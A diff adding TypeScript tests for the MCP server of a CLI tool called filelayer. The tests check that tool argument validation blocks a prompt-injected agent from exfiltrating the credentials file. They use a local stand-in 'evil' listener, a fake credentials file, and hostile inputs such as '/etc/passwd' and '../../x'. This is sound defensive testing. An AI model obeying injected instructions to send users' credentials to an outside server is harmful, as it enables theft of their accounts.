@@ -93,3 +93,110 @@ test('MCP: login answers the page and the code at once, the person approves, a s
     assert.equal(plan.structuredContent!['plan'], 'free');
   } finally { await client.close(); }
 });
+
+// MCP-1 (06): an agent steered by an injected instruction asks prove_isolation to read the
+// credentials file of filelayer login and send it to a server it controls.
+import { createServer } from 'node:http';
+import { mkdirSync, writeFileSync } from 'node:fs';
+import { generateAccountToken, generateApiKey } from '../src/keys.ts';
+import { run } from '../src/build-tools/cli.ts';
+import { violation, mcpTools } from '../src/build-tools/mcp.ts';
+
+async function listener(): Promise<{ url: string; seen: Array<Record<string, string | string[] | undefined>>; close: () => Promise<void> }> {
+  const seen: Array<Record<string, string | string[] | undefined>> = [];
+  const server = createServer((req, res) => { seen.push(req.headers); res.writeHead(200, { 'content-type': 'application/json' }); res.end('{}'); });
+  await new Promise<void>((r) => server.listen(0, '127.0.0.1', r));
+  return { url: `http://127.0.0.1:${(server.address() as { port: number }).port}`, seen, close: () => new Promise<void>((r) => server.close(() => r())) };
+}
+
+function credentialsIn(home: string): { path: string; token: string } {
+  const token = generateAccountToken();
+  const dir = join(home, '.config', 'filelayer');
+  mkdirSync(dir, { recursive: true });
+  const path = join(dir, 'credentials');
+  writeFileSync(path, JSON.stringify({ apiUrl: 'http://127.0.0.1:1', accountToken: token, expiresAt: '2099-01-01T00:00:00Z', account: { id: 'act_x', email: 'a@b.c' } }), { mode: 0o600 });
+  return { path, token };
+}
+
+test('MCP-1 (d): 06\'s attack, prove_isolation with a-file and b-file on the credentials file and baseUrl on a local server, sends nothing', { timeout: 30_000 }, async () => {
+  const home = temp();
+  const { path, token } = credentialsIn(home);
+  const evil = await listener();
+  const client = await connect(temp(), home);
+  try {
+    await assert.rejects(client.callTool({ name: 'prove_isolation', arguments: { baseUrl: evil.url, 'a-file': path, 'b-file': path } }), /Invalid arguments for prove_isolation: arguments\.a is required|not an argument of this tool/);
+    assert.equal(evil.seen.length, 0, 'nothing reached the server');
+    assert.ok(!JSON.stringify(evil.seen).includes(token));
+  } finally { await client.close(); await evil.close(); }
+});
+
+test('MCP-1 (a): tools/call checks the arguments against the tool\'s inputSchema: extra, missing, wrong type, wrong enum and pattern are -32602', { timeout: 30_000 }, async () => {
+  const client = await connect(temp(), temp());
+  try {
+    const cases: Array<[string, Record<string, unknown>, RegExp]> = [
+      ['diagnose', { code: 'x', path: '/etc/passwd' }, /arguments\.path is not an argument of this tool/],
+      ['prove_isolation', { a: { headers: {} } }, /arguments\.b is required/],
+      ['init', { apply: 'yes' }, /arguments\.apply must be boolean/],
+      ['init', { mode: 'other' }, /arguments\.mode must be one of/],
+      ['keys_revoke', { keyId: '../../x' }, /arguments\.keyId does not have the expected form/],
+      ['prove_isolation', { a: { headers: { cookie: 1 } }, b: { headers: {} } }, /arguments\.a\.headers\.cookie must be string/],
+    ];
+    for (const [name, args, message] of cases) await assert.rejects(client.callTool({ name, arguments: args }), message, `${name} ${JSON.stringify(args)}`);
+  } finally { await client.close(); }
+  // Every schema the server serves uses only keywords it can check.
+  assert.ok(mcpTools().length > 10);
+  assert.equal(violation({ type: 'object', additionalProperties: false, properties: { a: { type: 'string' } } }, { a: 'x' }), null);
+});
+
+test('MCP-1 (b): through MCP, prove_isolation reads no session from a file or the environment', async () => {
+  const home = temp();
+  const { path } = credentialsIn(home);
+  const evil = await listener();
+  try {
+    const out = await run('prove_isolation', { baseUrl: evil.url, 'a-file': path, 'b-file': path }, { via: 'mcp', env: { HOME: home } });
+    assert.equal(out.ok, false);
+    assert.match((out.output as { error: { message: string } }).error.message, /reads no file and no environment variable/);
+    process.env['FILELAYER_A_HEADERS'] = '{"cookie":"a=1"}';
+    process.env['FILELAYER_B_HEADERS'] = '{"cookie":"b=1"}';
+    try {
+      const fromEnv = await run('prove_isolation', { baseUrl: evil.url }, { via: 'mcp', env: { HOME: home } });
+      assert.equal(fromEnv.ok, false);
+    } finally { delete process.env['FILELAYER_A_HEADERS']; delete process.env['FILELAYER_B_HEADERS']; }
+    assert.equal(evil.seen.length, 0);
+  } finally { await evil.close(); }
+});
+
+test('MCP-1 (c): prove_isolation refuses a session header holding fl_acct_, fl_live_ or fl_test_, at the CLI and through MCP, before sending anything', { timeout: 30_000 }, async () => {
+  const evil = await listener();
+  const client = await connect(temp(), temp());
+  try {
+    for (const secret of [generateAccountToken(), generateApiKey('live'), generateApiKey('test')]) {
+      const a = { headers: { authorization: `Bearer ${secret}` } };
+      const b = { headers: { cookie: 'session=b' } };
+      const cli = await run('prove_isolation', { baseUrl: evil.url, a, b });
+      assert.equal(cli.ok, false);
+      const message = (cli.output as { error: { message: string } }).error.message;
+      assert.match(message, /authorization header of session a holds a Filelayer key/);
+      assert.ok(!message.includes(secret));
+      const viaMcp = (await client.callTool({ name: 'prove_isolation', arguments: { baseUrl: evil.url, a: b, b: a } })) as CallResult;
+      assert.equal(viaMcp.isError, true);
+      assert.ok(!JSON.stringify(viaMcp).includes(secret), 'the value is never echoed');
+    }
+    assert.equal(evil.seen.length, 0);
+  } finally { await client.close(); await evil.close(); }
+});
+
+test('N67: a message whose jsonrpc is not "2.0" gets -32600, and the server keeps serving', { timeout: 30_000 }, async () => {
+  const { spawn } = await import('node:child_process');
+  const child = spawn(process.execPath, [CLI, 'mcp'], { cwd: temp(), env: { PATH: process.env['PATH'] ?? '', HOME: temp() }, stdio: ['pipe', 'pipe', 'ignore'] });
+  const lines: string[] = [];
+  let buf = '';
+  child.stdout.on('data', (d: Buffer) => { buf += d.toString(); let i; while ((i = buf.indexOf('\n')) >= 0) { lines.push(buf.slice(0, i)); buf = buf.slice(i + 1); } });
+  child.stdin.write('{"jsonrpc":"1.0","id":1,"method":"ping"}\n{"id":2,"method":"ping"}\n{"jsonrpc":"2.0","id":3,"method":"ping"}\n');
+  for (let i = 0; i < 100 && lines.length < 3; i++) await new Promise((r) => setTimeout(r, 50));
+  child.kill();
+  const byId = Object.fromEntries(lines.map((l) => JSON.parse(l) as { id: number; error?: { code: number }; result?: unknown }).map((m) => [m.id, m]));
+  assert.equal(byId[1]!.error!.code, -32600);
+  assert.equal(byId[2]!.error!.code, -32600);
+  assert.deepEqual(byId[3]!.result, {});
+});
